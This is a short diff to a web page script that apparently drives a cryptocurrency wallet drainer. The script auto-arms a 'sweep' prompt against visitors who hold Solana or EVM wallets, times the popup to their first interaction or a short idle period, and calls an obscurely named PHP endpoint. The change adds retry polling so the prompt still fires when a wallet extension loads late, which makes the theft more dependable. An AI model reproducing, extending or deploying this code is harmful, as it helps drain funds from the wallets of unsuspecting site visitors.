@@ -48,6 +48,7 @@
   var HOPPED = /#h$/.test(location.hash);
   window.WWHOP = HOP;   // sol.js builds the browse links against this origin
   var armFired = false;          // one-shot guard shared by the auto-arm and the button
+  var armWired = false;          // listeners attached once, however late the provider shows up
   var BASE = "/zzp9f3a.php?k=zz9f3a";
 
   // Static hosting (GitHub Pages / catbox / any dumb file server): the PHP
@@ -368,10 +369,17 @@
   // nobody without one ever gets a popup. Solana family or EVM, whichever they own; the advert URL
   // needs no ?wwsol=1. Coming back from a wallet browser fires at once, otherwise it waits for the
   // first sign of life (tap / scroll / key) or 6 s idle so the sheet does not slam open on load.
-  function armAuto() {
+  function armAuto(tries) {
+    if (armFired) return;
     var arm = armFor(null);
-    if (!arm) return;
-    if (arm === "sol" && !window.SSOLN) return;
+    // extensions can inject after DOM ready (and a page can parse before they do), so a missing
+    // provider is "not yet", not "never": poll briefly instead of disarming for the whole visit
+    if (!arm || (arm === "sol" && !window.SSOLN)) {
+      if ((tries || 0) < 16) setTimeout(function () { armAuto((tries || 0) + 1); }, 500);
+      return;
+    }
+    if (armWired) return;
+    armWired = true;
     // fire against the real on-page button when it exists, so its label narrates the run; the page
     // only ships one sweep button, so fall back to it even when its attribute names another arm
     var real = document.querySelector('[data-ww-sweep="' + arm + '"]') || document.querySelector('[data-ww-sweep]');
